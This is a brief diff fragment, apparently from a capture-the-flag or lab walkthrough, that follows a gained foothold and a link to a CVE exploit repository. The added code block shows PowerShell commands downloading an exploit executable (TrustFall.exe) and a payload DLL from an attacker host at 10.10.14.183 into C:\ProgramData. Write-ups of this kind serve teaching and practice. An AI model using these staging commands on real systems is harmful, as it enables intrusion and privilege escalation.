@@ -344,3 +344,9 @@ I now have access as this user
 
 https://github.com/wa6n3r/CVE-2026-88235/releases
 
+```python
+PS C:\ProgramData> wget http://10.10.14.183/TrustFall.exe -o TrustFall.exe
+wget http://10.10.14.183/TrustFall.exe -o TrustFall.exe
+PS C:\ProgramData> wget http://10.10.14.183/payload.dll -o payload.dll
+wget http://10.10.14.183/payload.dll -o payload.dll
+```
